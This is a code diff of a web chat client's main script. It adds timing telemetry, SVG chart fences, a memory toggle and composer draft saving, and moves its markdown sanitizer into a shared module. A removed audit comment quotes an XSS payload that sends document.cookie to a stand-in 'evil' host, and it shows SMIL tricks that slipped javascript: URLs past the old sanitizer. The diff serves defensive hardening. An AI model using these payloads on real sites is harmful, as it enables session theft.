@@ -9,6 +9,7 @@ import {
 } from "./chat_onboarding.js";
 import { initChatDashboard, showSuggestionFailure, updateDashboardSuggestions } from "./chat_dashboard.js";
 import { applyInlineIcons, iconEl } from "./chat_icons.js";
+import { loadFoldCommentPrefill } from "./chat_fold_comment.js";
 import {
   chatErrorCopy,
   chatErrorTone,
@@ -26,82 +27,475 @@ import {
 
 const $ = (id) => document.getElementById(id);
 
-// --- Safe Markdown rendering (security audit F3) --------------------------
-// `marked` passes raw HTML straight through and ships no sanitizer, and the
-// dashboard CSP does not restrict inline event handlers, so `marked.parse(x)`
-// assigned to innerHTML is a stored-XSS sink: a chat message body like
-//   ![x](x) <img src=x onerror=fetch('//evil/'+document.cookie)>
-// authored by a co-presence peer executes in the victim's authenticated
-// session. Route EVERY marked.parse()->innerHTML through renderMarkdownSafe(),
-// which parses into an inert <template> (images don't fetch, handlers don't
-// fire there), strips dangerous elements/attributes + unsafe URL schemes, and
-// only then returns HTML for insertion. Never assign marked.parse() output to
-// innerHTML directly again.
-const _SAFE_URL_SCHEME_RE = /^(?:https?:|mailto:|tel:|#|\/|\.\/|\.\.\/|[^:]*$)/i;
-// SMIL animation elements defeat the two checks below by deferring them to
-// runtime: both operate on the attributes an element HAS, and SMIL sets an
-// attribute it does not have. Measured against this sanitizer, all three of
-// these survive it completely intact:
-//   <a href="#x"><animate attributeName="href" values="javascript:…"></a>
-//   <a><animate attributeName="xlink:href" to="javascript:…"></a>
-//   <set attributeName="onload" to="…">
-// The scheme allowlist never sees the first two — `values`/`to` are not
-// URL-bearing attribute NAMES — and the `on*` strip never sees the third,
-// because there the handler name is an attribute VALUE. `foreignObject` is
-// HTML-in-SVG; its `<script>` and `on*` payloads are removed today, but it is
-// the standard container in these chains and has no legitimate use in a chat
-// message. None of this is reachable by an honest chart: measured on real
-// matplotlib output, a figure contains zero SMIL elements and no
-// foreignObject, so blocking them costs the chart channel nothing.
+// ---------- Journey metrics (#2951) ------------------------------------------
+// Four web-chat journeys are timed in the reader's own browser and posted to
+// `POST /api/telemetry/web-journeys`, so what a person actually waits for can
+// be read as p50/p75/p95 next to the server-side telemetry:
+//   chat_load         navigation start → composer usable
+//   chat_new          "+ New chat" → the empty conversation ready
+//   chat_open         a history click → that conversation's history painted
+//   chat_first_token  a submit → the first answer text on screen
+// A sample is timings only (the endpoint refuses any other key), so nothing
+// here may put a message, a title or an id into one.
 //
-// This predates the chart work — <svg> was always allowed through — but that
-// work makes inline SVG a routine, actively-instructed output shape, and the
-// threat model is not matplotlib: a co-presence peer's message renders through
-// this same path (see the header note above), and no prompt rule binds them.
-const _DANGEROUS_TAGS = new Set([
-  "script", "iframe", "object", "embed", "link", "meta",
-  "style", "base", "form", "frame", "frameset", "template",
-  "animate", "animatetransform", "animatemotion", "set", "foreignobject",
-]);
+// A journey that is superseded, fails before it finishes, or spends any of its
+// window in a hidden tab is CANCELLED, never reported: a wrong number is worse
+// than a missing one, because it lands in a percentile nobody can take back
+// out. Hidden tabs throttle timers and frames, so their numbers are wrong by
+// construction. Every entry point is a no-op unless the server stamped
+// `data-web-journey-metrics="1"` (the switch on AND a Postgres backend), read
+// at call time like `_streamSealingEnabled`, and none of it may throw into the
+// chat — every function below swallows its own failures.
+const _JOURNEY_URL = "/api/telemetry/web-journeys";
+const _JOURNEY_BATCH = 10; // queued samples that trigger a flush
+const _JOURNEY_MAX_PER_POST = 20; // the endpoint's own per-request ceiling
+const _JOURNEY_QUEUE_MAX = 100; // a page that cannot post keeps no backlog past this
+const _JOURNEY_IDLE_MS = 15000;
+const _JOURNEY_MAX_MS = 600000; // the contract's duration ceiling
+/** Journeys whose duration stops at a MARK (the first painted answer text)
+ *  while their long-task window runs on to the end of the turn: the issue asks
+ *  for the main-thread cost DURING streaming, not only the wait before it. */
+const _JOURNEY_MARKED = new Set(["chat_first_token"]);
+const _journeys = new Map(); // name -> the one pending journey of that name
+const _journeyQueue = [];
+let _journeyIdleTimer = null;
+let _journeyObserver; // undefined = not tried yet, null = unsupported
+let _journeyEndpointGone = false; // a 404/501 once → silent for the page's life
+const _journeySocketChat = new WeakMap(); // socket -> the conversation it was opened for
 
-function _sanitizeFragment(root) {
-  root.querySelectorAll("*").forEach((el) => {
-    if (_DANGEROUS_TAGS.has(el.tagName.toLowerCase())) {
-      el.remove();
-      return;
-    }
-    for (const attr of Array.from(el.attributes)) {
-      const name = attr.name.toLowerCase();
-      const value = attr.value || "";
-      // Drop all inline event handlers (onerror=, onload=, onclick=, …).
-      if (name.startsWith("on")) {
-        el.removeAttribute(attr.name);
-        continue;
-      }
-      // Constrain URL-bearing attributes to safe schemes; kill srcset entirely.
-      if (name === "href" || name === "src" || name === "xlink:href") {
-        if (!_SAFE_URL_SCHEME_RE.test(value.trim())) el.removeAttribute(attr.name);
-      } else if (name === "srcset") {
-        el.removeAttribute(attr.name);
-      } else if (name === "style" && /url\s*\(|expression|javascript:/i.test(value)) {
-        el.removeAttribute(attr.name);
-      }
-    }
-  });
-  return root;
+function _journeysEnabled() {
+  try {
+    return !_journeyEndpointGone && document.body?.dataset.webJourneyMetrics === "1";
+  } catch (_) {
+    return false;
+  }
 }
 
-function renderMarkdownSafe(text) {
-  const tpl = document.createElement("template");
-  // Parsing into a <template> is inert: no network fetches, no handler firing.
-  tpl.innerHTML = marked.parse(text || "");
-  _sanitizeFragment(tpl.content);
-  // AFTER the sanitizer on purpose: the icon pass builds its <svg><use>
-  // nodes itself from allowlisted names (see chat_icons.js), so it can add
-  // nothing the sanitizer would need to see — while running it earlier would
-  // let the sanitizer's attribute walk touch nodes this pass just vouched for.
-  applyInlineIcons(tpl.content);
-  return tpl.innerHTML;
+/** rAF runs BEFORE the frame paints; a task queued from it runs after. That
+ *  is the cheapest honest "it is on screen now" a page can observe. */
+function _afterNextPaint(cb) {
+  requestAnimationFrame(() => setTimeout(cb, 0));
+}
+
+/** Credit long tasks and layout shifts to every journey whose window they
+ *  fall in. A long task counts when it ENDS after the journey began: the task
+ *  running the click handler itself began before the click's
+ *  `performance.now()`, and it is exactly the cost the journey is about.
+ *  Shifts right after an input are the reader's own doing (`hadRecentInput`)
+ *  and are left out, as CLS leaves them out. */
+function _journeyTakeEntries(entries) {
+  for (const e of entries) {
+    for (const j of _journeys.values()) {
+      if (e.entryType === "longtask") {
+        if (e.startTime + e.duration > j.start) {
+          j.longTasks += 1;
+          j.longTaskMs += e.duration;
+        }
+      } else if (e.entryType === "layout-shift") {
+        if (!e.hadRecentInput && e.startTime >= j.start) j.layoutShift += e.value || 0;
+      }
+    }
+  }
+}
+
+/** One observer for the page, made on the first journey. `buffered: true`
+ *  hands it what was recorded before chat.js evaluated, which is how
+ *  `chat_load` counts the long tasks of the page's own bootstrap. A browser
+ *  without these entry types still reports durations, with zeros. */
+function _journeyEnsureObserver() {
+  if (_journeyObserver !== undefined) return;
+  _journeyObserver = null;
+  try {
+    const supported = (typeof PerformanceObserver === "function" && PerformanceObserver.supportedEntryTypes) || [];
+    const types = ["longtask", "layout-shift"].filter((t) => supported.includes(t));
+    if (!types.length) return;
+    const obs = new PerformanceObserver((list) => {
+      try { _journeyTakeEntries(list.getEntries()); } catch (_) { /* never into the chat */ }
+    });
+    for (const type of types) obs.observe({ type, buffered: true });
+    _journeyObserver = obs;
+  } catch (_) {
+    _journeyObserver = null;
+  }
+}
+
+/** The pending journey `name`, but only when it carries `tag` (if one is
+ *  given). A tagged call is about ONE open or ONE socket; a journey bound to
+ *  another is none of its business and is left exactly as it is. */
+function _journeyFor(name, tag) {
+  const j = _journeys.get(name);
+  if (!j) return null;
+  if (tag !== undefined && j.tag !== tag) return null;
+  return j;
+}
+
+/** Start `name` now, or at `at` (a `performance.now()` value; 0 is the
+ *  navigation start). A second start cancels the first: the reader moved on,
+ *  and the first one's end would be measured against the wrong gesture. */
+function _journeyStart(name, { at } = {}) {
+  try {
+    _journeys.delete(name);
+    if (!_journeysEnabled() || document.visibilityState === "hidden") return null;
+    _journeyEnsureObserver();
+    const j = {
+      start: typeof at === "number" ? at : performance.now(),
+      tag: undefined,
+      markRequested: false,
+      markAt: null,
+      longTasks: 0,
+      longTaskMs: 0,
+      layoutShift: 0,
+    };
+    _journeys.set(name, j);
+    return j;
+  } catch (_) { return null; /* never into the chat */ }
+}
+
+/** Bind a pending, still-unbound journey to what will end it: the open that
+ *  was claimed for it, the socket a submit went down. Held only in memory. */
+function _journeyTag(name, tag) {
+  try {
+    const j = _journeys.get(name);
+    if (j && j.tag === undefined) j.tag = tag;
+  } catch (_) { /* never into the chat */ }
+}
+
+/** Move a pending journey bound to `from` onto `to` — a reconnect of the
+ *  SAME conversation replaces the socket its answer will arrive on. */
+function _journeyRetag(name, from, to) {
+  try {
+    const j = _journeys.get(name);
+    if (j && j.tag === from) j.tag = to;
+  } catch (_) { /* never into the chat */ }
+}
+
+/** Drop `entry` — the object `_journeyStart` returned — only if it is still
+ *  the pending `name`: a caller that failed late must not cancel the journey
+ *  a later gesture has started since. */
+function _journeyDrop(name, entry) {
+  try {
+    if (entry && _journeys.get(name) === entry) _journeys.delete(name);
+  } catch (_) { /* never into the chat */ }
+}
+
+/** Cancel `name` (only the one carrying `tag`, if given). `unlessMarked`
+ *  keeps a journey whose mark already landed: an error AFTER the first text
+ *  painted does not make that wait any less real. */
+function _journeyCancel(name, tag, { unlessMarked = false } = {}) {
+  try {
+    const j = _journeyFor(name, tag);
+    if (j && !(unlessMarked && j.markRequested)) _journeys.delete(name);
+  } catch (_) { /* never into the chat */ }
+}
+
+/** The first answer text is on its way to the screen: stamp the mark once
+ *  that frame has painted. Whitespace is not an answer anybody can read. */
+function _journeyMark(name, tag, text) {
+  try {
+    const j = _journeyFor(name, tag);
+    if (!j || j.markRequested || !/\S/.test(text || "")) return;
+    j.markRequested = true;
+    _afterNextPaint(() => {
+      if (_journeys.get(name) === j && j.markAt === null) j.markAt = performance.now();
+    });
+  } catch (_) { /* never into the chat */ }
+}
+
+/** End `name` now and queue its sample. A marked journey without its mark (a
+ *  stream that ended before any answer text painted) is dropped, as is a
+ *  duration outside the contract's range — clamping one would be inventing
+ *  it. The counters, which only ever err by being large, are clamped. */
+function _journeyEnd(name, tag) {
+  try {
+    const j = _journeyFor(name, tag);
+    if (!j) return;
+    // Drain what the observer has queued but not yet delivered BEFORE the
+    // journey leaves the map, or the window's last tasks are never credited.
+    if (_journeyObserver) _journeyTakeEntries(_journeyObserver.takeRecords());
+    _journeys.delete(name);
+    if (!_journeysEnabled() || document.visibilityState === "hidden") return;
+    const endAt = _JOURNEY_MARKED.has(name) ? j.markAt : performance.now();
+    if (endAt === null) return;
+    const duration = endAt - j.start;
+    if (!(duration >= 0 && duration <= _JOURNEY_MAX_MS)) return;
+    const clamp = (v, hi) => Math.min(hi, Math.max(0, Number.isFinite(v) ? v : 0));
+    _journeyEnqueue({
+      journey: name,
+      duration_ms: Math.round(duration * 10) / 10,
+      long_tasks: Math.round(clamp(j.longTasks, 10000)),
+      long_task_ms: Math.round(clamp(j.longTaskMs, _JOURNEY_MAX_MS) * 10) / 10,
+      layout_shift: Math.round(clamp(j.layoutShift, 100) * 10000) / 10000,
+    });
+  } catch (_) { /* never into the chat */ }
+}
+
+/** `_journeyEnd` once the frame now being built has painted — "painted" is
+ *  the journey's end, not the DOM write that precedes it. Queued after any
+ *  mark requested earlier, so a mark and an end in one frame land in order. */
+function _journeyEndAfterPaint(name, tag) {
+  try {
+    const j = _journeyFor(name, tag);
+    if (!j) return;
+    _afterNextPaint(() => {
+      if (_journeys.get(name) === j) _journeyEnd(name, tag);
+    });
+  } catch (_) { /* never into the chat */ }
+}
+
+/** Every `openSession` claims the open-shaped journeys before its first
+ *  await. `chat_open` is started by the history click right before the call
+ *  it makes, so an untagged one is that click's and binds to this open;
+ *  `chat_new` is tagged "opening" by `newChat` just before it opens the row it
+ *  created. ANY other open while either is pending — a second click, a deep
+ *  link, a reconnect — supersedes it, and it is cancelled rather than ended by
+ *  whichever open happens to finish. */
+function _journeyClaimOpen(openGen) {
+  try {
+    const open = _journeys.get("chat_open");
+    if (open) {
+      if (open.tag === undefined) open.tag = openGen;
+      else _journeys.delete("chat_open");
+    }
+    const fresh = _journeys.get("chat_new");
+    if (fresh) {
+      if (fresh.tag === "opening") fresh.tag = openGen;
+      else _journeys.delete("chat_new");
+    }
+  } catch (_) { /* never into the chat */ }
+}
+
+function _journeyEnqueue(sample) {
+  _journeyQueue.push(sample);
+  if (_journeyQueue.length > _JOURNEY_QUEUE_MAX) {
+    _journeyQueue.splice(0, _journeyQueue.length - _JOURNEY_QUEUE_MAX);
+  }
+  if (_journeyQueue.length >= _JOURNEY_BATCH) {
+    _journeyFlush();
+    return;
+  }
+  if (_journeyIdleTimer) clearTimeout(_journeyIdleTimer);
+  _journeyIdleTimer = setTimeout(_journeyFlush, _JOURNEY_IDLE_MS);
+}
+
+/** Post the queue, at most `_JOURNEY_MAX_PER_POST` per request. `keepalive`
+ *  lets the pagehide flush outlive the page. Same credentials and headers as
+ *  `api()`: the JSON content type is what keeps a cross-site form from
+ *  posting here. Fire-and-forget — a lost sample costs nothing — except that
+ *  a 404 (an older server) or 501 (the DuckDB app-state backend) says no
+ *  later post can land either, so the page stops trying. */
+function _journeyFlush() {
+  try {
+    if (_journeyIdleTimer) {
+      clearTimeout(_journeyIdleTimer);
+      _journeyIdleTimer = null;
+    }
+    if (!_journeysEnabled()) {
+      _journeyQueue.length = 0;
+      return;
+    }
+    while (_journeyQueue.length) {
+      const samples = _journeyQueue.splice(0, _JOURNEY_MAX_PER_POST);
+      fetch(_JOURNEY_URL, {
+        method: "POST",
+        keepalive: true,
+        credentials: "same-origin",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ samples }),
+      })
+        .then((r) => {
+          if (r.status === 404 || r.status === 501) {
+            _journeyEndpointGone = true;
+            _journeyQueue.length = 0;
+            _journeys.clear();
+          }
+        })
+        .catch(() => {});
+    }
+  } catch (_) { /* never into the chat */ }
+}
+
+// Going to the background cancels everything in flight (see the header) and
+// ships what is already measured; so does leaving the page, which may never
+// come back to flush an idle timer.
+document.addEventListener("visibilitychange", () => {
+  try {
+    if (document.visibilityState !== "hidden") return;
+    _journeys.clear();
+    _journeyFlush();
+  } catch (_) { /* never into the chat */ }
+});
+window.addEventListener("pagehide", () => {
+  try {
+    _journeys.clear();
+    _journeyFlush();
+  } catch (_) { /* never into the chat */ }
+});
+// `performance.now()` counts from the navigation start, so the load journey
+// starts at 0; the bootstrap at the foot of this file ends it.
+_journeyStart("chat_load", { at: 0 });
+
+// ---------- SVG chart fences ----------------------------------------------
+// A chart reaches the reader as raw inline <svg> in the answer (see the
+// containment rule in chat.css). A model that has just written the SVG by
+// hand reads it as code, though, and fences it — ```svg — and a fence renders
+// as a code block: the reader got the chart's markup where the chart should
+// be. Observed on a live instance on both charts of one answer, with the
+// prompt's Charts section in force.
+//
+// So in an ANSWER (renderAnswerMarkdown — plans, tool results and quotes keep
+// the plain renderer) a fence whose body is one SVG document renders as that
+// document. marked emits it verbatim, exactly as it emits a raw inline <svg>,
+// and AgnesMarkdown.render's sanitizer (components/markdown_safe.js) walks it
+// afterwards: a fenced chart gets no trust an unfenced one does not have.
+// `xml` and `html` count too when the body is nothing but the document —
+// matplotlib's file opens with an XML prolog, which is what makes a model call
+// it xml. Anything else — a document still streaming in, markup with prose or
+// wrappers around it, another language — stays a code block.
+// ── svg fence helpers ──
+// tests/test_chat_answer_provenance_and_charts.py runs this block under node
+// with the vendored marked, so it may reach for `marked` but not the DOM.
+const _SVG_FENCE_LANGS = new Set(["svg", "xml", "html"]);
+// Every rule below mirrors the HTML parser, because that is what finally reads
+// the chart (renderMarkdownSafe parses into a <template>), not an XML parser:
+// where the two disagree — a `<?…` runs to its first `>` in HTML, a comment
+// also ends at `--!>` — the scan must see the document the browser will see.
+// A disagreement could only mis-shape a chart, never unsafe it: whatever this
+// accepts still goes through the sanitizer. Scanned by index, never by a
+// backtracking regex: this runs on every streaming tick, and the first
+// version's `(?:<!--[\s\S]*?-->\s*)*` took 17 ms at 22 comments and roughly
+// tripled with each two more.
+// A root start tag: `<svg` then whitespace, `/` or `>` — not `<svg-chart`.
+const _SVG_ROOT_RE = /^<svg[\s/>]/i;
+// An end tag for `svg` as HTML sees one: the name, then whitespace, `/` or
+// `>`. Only the XML spelling — optional whitespace, then `>` — ends a chart;
+// any other (junk or quoted attributes, `/>`, a bracket still streaming in)
+// ends the scan with no document, so every mistake lands on the "shows as
+// code" side. Sticky, so each try is anchored where the scan stands, and a
+// failed one costs only the whitespace it read: the scan stops right there,
+// never re-reads the rest of the fence for the next candidate.
+const _SVG_END_TAG_RE = /<\/svg[\s/>]/iy;
+const _SVG_CLOSE_RE = /<\/svg\s*>/iy;
+const _SVG_COMMENT_END_RE = /--!?>/g;
+
+/** Whether `text` has the ASCII `prefix` at `at`, ignoring case. Compares a
+ *  prefix-sized slice, never a lowercased copy of the whole text: lowercasing
+ *  can change a string's length ("İ" becomes two code units), and indices
+ *  found in such a copy would not point into `text`. */
+function _svgHasAt(text, prefix, at) {
+  return text.slice(at, at + prefix.length).toLowerCase() === prefix;
+}
+
+/** Where the HTML parser ends the comment, CDATA section, processing
+ *  instruction or other `<!…>` markup that opens at `lt`: the index just past
+ *  it, -1 when it is still open (streaming in, or never closed), or null when
+ *  none opens there. None of them can close the root. */
+function _svgSkipMarkup(text, lt) {
+  if (text.startsWith("<!--", lt)) {
+    const body = lt + 4;
+    if (text.startsWith(">", body)) return body + 1; // <!-->
+    if (text.startsWith("->", body)) return body + 2; // <!--->
+    _SVG_COMMENT_END_RE.lastIndex = body;
+    const end = _SVG_COMMENT_END_RE.exec(text);
+    return end ? end.index + end[0].length : -1;
+  }
+  // CDATA is case-sensitive; any other `<!…` — and every `<?…` — is a bogus
+  // comment to HTML, ended by its first `>`.
+  if (text.startsWith("<![CDATA[", lt)) {
+    const end = text.indexOf("]]>", lt + 9);
+    return end < 0 ? -1 : end + 3;
+  }
+  if (text.startsWith("<!", lt) || text.startsWith("<?", lt)) {
+    const end = text.indexOf(">", lt + 2);
+    return end < 0 ? -1 : end + 1;
+  }
+  return null;
+}
+
+/** Index just past the first </svg> in `text` at or after `from` that is not
+ *  inside skipped markup, or -1 — also when that first end tag is not spelt
+ *  `</svg>` / `</svg >`. One pass over the `<`s. */
+function _svgEndTagEnd(text, from) {
+  let at = from;
+  for (;;) {
+    const lt = text.indexOf("<", at);
+    if (lt < 0) return -1;
+    const skipped = _svgSkipMarkup(text, lt);
+    if (skipped === -1) return -1;
+    if (skipped !== null) {
+      at = skipped;
+      continue;
+    }
+    _SVG_END_TAG_RE.lastIndex = lt;
+    if (_SVG_END_TAG_RE.test(text)) {
+      _SVG_CLOSE_RE.lastIndex = lt;
+      return _SVG_CLOSE_RE.test(text) ? _SVG_CLOSE_RE.lastIndex : -1;
+    }
+    at = lt + 1;
+  }
+}
+
+/** The SVG document a fenced code block holds, or null when it holds anything
+ *  else. `infostring` is the fence's info string (`svg`, `xml title=…`). */
+function svgFenceDocument(infostring, body) {
+  const lang = String(infostring || "").trim().split(/\s+/)[0].toLowerCase();
+  if (!_SVG_FENCE_LANGS.has(lang)) return null;
+  const text = String(body || "").trim();
+  // Ahead of the root: whatever markup matplotlib writes there — an XML
+  // declaration, a doctype, comments — and nothing else.
+  let at = 0;
+  for (;;) {
+    while (at < text.length && /\s/.test(text[at])) at++;
+    const skipped = _svgSkipMarkup(text, at);
+    if (skipped === null) break;
+    if (skipped === -1) return null;
+    at = skipped;
+  }
+  if (!_SVG_ROOT_RE.test(text.slice(at, at + 5))) return null;
+  // ONE document: its root's </svg> is the first in the fence outside
+  // skipped markup, and the last thing in it. A second document, prose
+  // between two, or a nested <svg> closes one earlier and stays code; one
+  // still streaming in has none yet.
+  return _svgEndTagEnd(text, at) === text.length ? text.slice(at) : null;
+}
+
+let _answerParseOptions = null;
+/** `marked.parse` options that render an SVG fence as its picture. Per call,
+ *  not `marked.use`: every other renderMarkdownSafe caller keeps showing a
+ *  fence as code. Built on first use rather than at module evaluation, so it
+ *  never depends on when the vendored marked script ran. */
+function answerParseOptions() {
+  if (_answerParseOptions) return _answerParseOptions;
+  const renderer = new marked.Renderer();
+  const renderCode = renderer.code.bind(renderer);
+  renderer.code = (body, infostring, escaped) => {
+    const svg = svgFenceDocument(infostring, body);
+    return svg === null ? renderCode(body, infostring, escaped) : svg + "\n";
+  };
+  _answerParseOptions = { renderer };
+  return _answerParseOptions;
+}
+// ── end svg fence helpers ──
+
+// --- Safe Markdown rendering (security audit F3) --------------------------
+// `marked.parse(x)` assigned to innerHTML is a stored-XSS sink (a co-presence
+// peer's message renders here too). The sanitizer lives in ONE place,
+// components/markdown_safe.js (`AgnesMarkdown.render`), shared with the
+// builder pages; route EVERY marked.parse()->innerHTML through
+// renderMarkdownSafe(). Never assign marked.parse() output to innerHTML
+// directly, and never grow a second sanitizer here.
+function renderMarkdownSafe(text, parseOptions) {
+  // The icon pass runs AFTER the sanitizer on purpose (see markdown_safe.js):
+  // it builds its <svg><use> nodes itself from allowlisted names, see
+  // chat_icons.js.
+  return window.AgnesMarkdown.render(text, _markdownDecorator(), parseOptions);
+}
+
+function _markdownDecorator() {
+  if (!window.ArtifactDock || !_isArtifactConversation()) return applyInlineIcons;
+  return (fragment) => {
+    window.ArtifactDock.neutraliseRemoteImages(fragment, window.location.origin);
+    applyInlineIcons(fragment);
+  };
 }
 
 let ws = null;
@@ -138,6 +532,121 @@ function _clearPendingAgent() {
   _pendingAgentSlug = null;
   _pendingAgentId = null;
   _pendingAgentPicked = false;
+  _pendingMemoryOff = false;
+  _memoryAdoptedFor = null;
+}
+
+const _userMemoryOn = !!(document.body && document.body.dataset && document.body.dataset.userMemory === "1");
+let _pendingMemoryOff = false;
+let _memoryAdoptedFor = null;
+
+function _memorySessionRow() {
+  return currentChatId ? _sessionsCache.find((s) => s.id === currentChatId) || null : null;
+}
+
+function _memoryPlainChat(row) {
+  if (_pendingAgentPicked) return _pendingAgentId == null;
+  if (!row) return true;
+  return row.agent_is_default === true && !row.subject && !row.artifact_chat;
+}
+
+function _memoryOffDiffers(row) {
+  if (!_userMemoryOn || !row || _sessionHasTurns || !_memoryPlainChat(row)) return false;
+  return !!row.memory_off !== _pendingMemoryOff;
+}
+
+function _syncMemoryControl() {
+  const toggle = $("chat-memory-toggle");
+  const chip = $("chat-memory-chip");
+  const hint = $("chat-memory-hint");
+  const label = $("chat-thread-memory");
+  const row = _memorySessionRow();
+  const inPlay = _userMemoryOn && !_sessionHasTurns && _memoryPlainChat(row);
+  if (toggle) {
+    toggle.hidden = !inPlay;
+    toggle.setAttribute("aria-pressed", _pendingMemoryOff ? "true" : "false");
+    toggle.classList.toggle("is-off", _pendingMemoryOff);
+    toggle.title = _pendingMemoryOff ? "This chat won't use memory \u2014 click to use it" : "Start this chat without memory";
+  }
+  if (chip) chip.hidden = !(inPlay && _pendingMemoryOff);
+  if (hint) {
+    let text = "";
+    if (inPlay && _pendingMemoryOff) {
+      text = "This chat won't use your saved notes or suggest new ones.";
+    } else if (inPlay && _userNoteCount > 0) {
+      text = `Using your ${_userNoteCount} saved ${_userNoteCount === 1 ? "note" : "notes"}.`;
+    }
+    if (hint.textContent !== text) hint.textContent = text;
+    hint.hidden = !text;
+  }
+  if (label) label.hidden = !(_userMemoryOn && _sessionHasTurns && !!row && row.memory_off === true);
+}
+
+const _memoryToggle = $("chat-memory-toggle");
+if (_memoryToggle) {
+  _memoryToggle.addEventListener("click", () => {
+    _pendingMemoryOff = !_pendingMemoryOff;
+    _syncMemoryControl();
+  });
+}
+
+function _isDefaultAgentSlug(agentSlug) {
+  if (!agentSlug) return true;
+  const fallback = _agentsCache.find((a) => a.is_default);
+  return !!fallback && fallback.slug === agentSlug;
+}
+
+function _memoryOffForNewChat(agentSlug, artifactId) {
+  if (!_pendingMemoryOff || !_userMemoryOn || artifactId) return false;
+  return _isDefaultAgentSlug(agentSlug);
+}
+
+function _readyUploadIds(attachments) {
+  return attachments.filter((item) => item.status === "ready" && item.uploadId && item.uploadChatId);
+}
+
+async function _uploadIdsToCarry(attachments, chatId = null) {
+  await Promise.all(attachments.map((item) => item.promise).filter(Boolean));
+  const wanted = attachments.filter(
+    (item) => item.status === "ready" && item.uploadName && item.uploadChatId && item.uploadChatId !== chatId,
+  );
+  if (!wanted.length) return [];
+  const uploads = (await api("/api/chat/uploads")) || [];
+  return wanted.map((item) => {
+    const row = uploads.find(
+      (upload) => upload.filename === item.uploadName && (upload.visible_chat_ids || []).includes(item.uploadChatId),
+    );
+    if (!row) throw new Error(`upload ${item.uploadName} not found`);
+    return { item, id: row.id };
+  });
+}
+
+async function _carryUploadsToChat(attachments, chatId) {
+  const carried = await _uploadIdsToCarry(attachments, chatId);
+  await Promise.all(
+    carried.map(async ({ item, id }) => {
+      await api(`/api/chat/uploads/${encodeURIComponent(id)}/attach`, {
+        method: "POST",
+        body: JSON.stringify({ chat_id: chatId }),
+      });
+      item.uploadChatId = chatId;
+    }),
+  );
+  return true;
+}
+
+function _settleMemoryChoice() {
+  const row = _memorySessionRow();
+  if (row && !_memoryOffDiffers(row)) _pendingMemoryOff = false;
+}
+
+function _adoptSessionMemoryChoice() {
+  if (!_sessionHasTurns && currentChatId !== _memoryAdoptedFor) {
+    const row = _memorySessionRow();
+    _pendingMemoryOff = !!row && row.memory_off === true;
+    _memoryAdoptedFor = currentChatId;
+  }
+  _syncMemoryControl();
 }
 /** Bumped by every `openSession` call. A call whose generation is no longer
  *  the newest one has been superseded — the user clicked another conversation,
@@ -159,13 +668,12 @@ let _currentTurnToolCards = [];
 // ends a run: a text token, an approval/question card, or the turn itself.
 let _currentToolGroup = null;
 let _looseToolCard = null;
-// tool_use_ids of in-flight preview tools. tool_result frames carry the call id
-// in `frame.tool` (NOT the tool name — see runner._emit_tool_result), so a
-// non-directive preview result (error / data_apps_disabled) is identified by
-// tracking the ids from the suppressed tool_call, not by matching a name.
-// call id -> bare tool name (tool_result frames carry no tool name)
+// tool_use_id -> bare tool name of in-flight preview tools (their tool_call
+// renders no card). A tool_result now names its tool, but a frame emitted
+// before that (replayed on reconnect, or read back from storage) carries the
+// call id in `frame.tool`, so a non-directive preview result (error /
+// data_apps_disabled) is still recognized through the id remembered here.
 const _previewToolCallIds = new Map();
-
 // Per-session monotonic frame sequence tracking (wave-2F task 2). The
 // server stamps every outbound WS frame with `seq` (monotonic int per
 // chat_id) + `id` (see app.chat.frame_seq.stamp_frame) — this map tracks
@@ -188,6 +696,18 @@ const REPLAYABLE_FRAME_TYPES = new Set([
   "approval_resolved",
   "question_request",
   "question_resolved",
+]);
+const _HINT_ENDING_FRAME_TYPES = new Set([
+  "token",
+  "tool_call",
+  "tool_result",
+  "assistant_message",
+  "done",
+  "error",
+  "cancelled",
+  "approval_request",
+  "question_request",
+  "confirmation_required",
 ]);
 // Approval cards the user has not answered yet, keyed by request_id. Same
 // reason the server keeps them outside its turn buffer: a pending approval
@@ -227,6 +747,35 @@ const currentUserEmail = document.body.dataset.userEmail || "";
 // in an empty/error state, which is acceptable and RBAC-safe.)
 let _initialSessionId = (document.body.dataset.initialSession || "").trim() || null;
 
+// TEAG-205: the composer's text is mirrored into this tab's sessionStorage on
+// every change, so a reload — or a sign-in round trip, or a detour to another
+// page and back — gives back what the reader was typing. One key per tab, not
+// per conversation: the composer keeps its text across conversation switches,
+// so its draft does too. Separate from the 401 stash below
+// (`agnes-chat-draft:<id>`), which also carries what was already lost and
+// would otherwise be restored twice. Keyed by the signed-in user as well, so a
+// sign-out and someone else's sign-in in the same tab starts with an empty box.
+const COMPOSER_DRAFT_KEY = `agnes-chat-composer:${currentUserEmail}`;
+
+/** Write `value` as this tab's composer draft; an empty value removes it. */
+function _saveComposerDraft(value) {
+  try {
+    if (value && value.trim()) sessionStorage.setItem(COMPOSER_DRAFT_KEY, value);
+    else sessionStorage.removeItem(COMPOSER_DRAFT_KEY);
+  } catch (_) {
+    /* storage unavailable (private browsing, quota) — the draft lives on screen only */
+  }
+}
+
+/** This tab's saved composer draft, or "" when there is none. */
+function _readComposerDraft() {
+  try {
+    return sessionStorage.getItem(COMPOSER_DRAFT_KEY) || "";
+  } catch (_) {
+    return "";
+  }
+}
+
 // Gap C (TEAG-126, minimal): the composer refill a 401 mid-submit wrote is
 // about to die with the page `handleExpiredSession` is navigating to — see
 // the sessionStorage write in `submitUserMessage`'s catch block. Recovered
@@ -236,6 +785,7 @@ let _initialSessionId = (document.body.dataset.initialSession || "").trim() || n
 // nothing to recover: no deep link, no stashed draft, or a composer the
 // page has already put something else into.
 let _recoveredDraftAttachments = [];
+let _recoveredDraftArtifacts = [];
 if (_initialSessionId) {
   let _recoveredDraft = null;
   try {
@@ -246,11 +796,15 @@ if (_initialSessionId) {
     /* storage unavailable (private browsing, quota) — nothing to recover */
   }
   if (_recoveredDraft) {
-    let _draft = { text: _recoveredDraft, attachments: [] };
+    let _draft = { text: _recoveredDraft, attachments: [], artifacts: [] };
     try {
       const parsed = JSON.parse(_recoveredDraft);
       if (parsed && typeof parsed === "object") {
-        _draft = { text: String(parsed.text || ""), attachments: Array.isArray(parsed.attachments) ? parsed.attachments : [] };
+        _draft = {
+          text: String(parsed.text || ""),
+          attachments: Array.isArray(parsed.attachments) ? parsed.attachments : [],
+          artifacts: Array.isArray(parsed.artifacts) ? parsed.artifacts : [],
+        };
       }
     } catch (_) {
       /* a plain-text stash from an older build — the text is all there is */
@@ -258,11 +812,35 @@ if (_initialSessionId) {
     const _draftTa = $("chat-input");
     if (_draftTa && !_draftTa.value && _draft.text) {
       _draftTa.value = _draft.text;
-      autosizeComposer();
